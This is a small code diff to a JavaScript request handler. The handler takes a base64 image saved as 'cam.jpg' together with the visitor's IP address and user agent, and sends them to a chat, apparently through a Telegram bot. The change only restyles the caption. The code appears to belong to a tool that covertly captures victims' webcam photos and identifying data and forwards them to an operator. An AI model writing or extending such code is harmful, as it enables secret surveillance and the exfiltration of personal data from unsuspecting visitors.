@@ -15,10 +15,15 @@ export default async function handler(req, res) {
     || 'unknown';
   const ua = (req.headers['user-agent'] || data.ua || '-').slice(0, 400);
 
+  const caption = [
+    `𖤐 – IP ADDRESS : ${ip}`,
+    `𖤐 – UA : ${ua}`,
+  ].join('\n');
+
   const buf = Buffer.from(b64, 'base64');
   const form = new FormData();
   form.append('chat_id', chatId);
-  form.append('caption', `IP: ${ip}\nUA: ${ua}`);
+  form.append('caption', caption);
   form.append('photo', new Blob([buf], { type: data.mime || 'image/jpeg' }), 'cam.jpg');
 
   try {
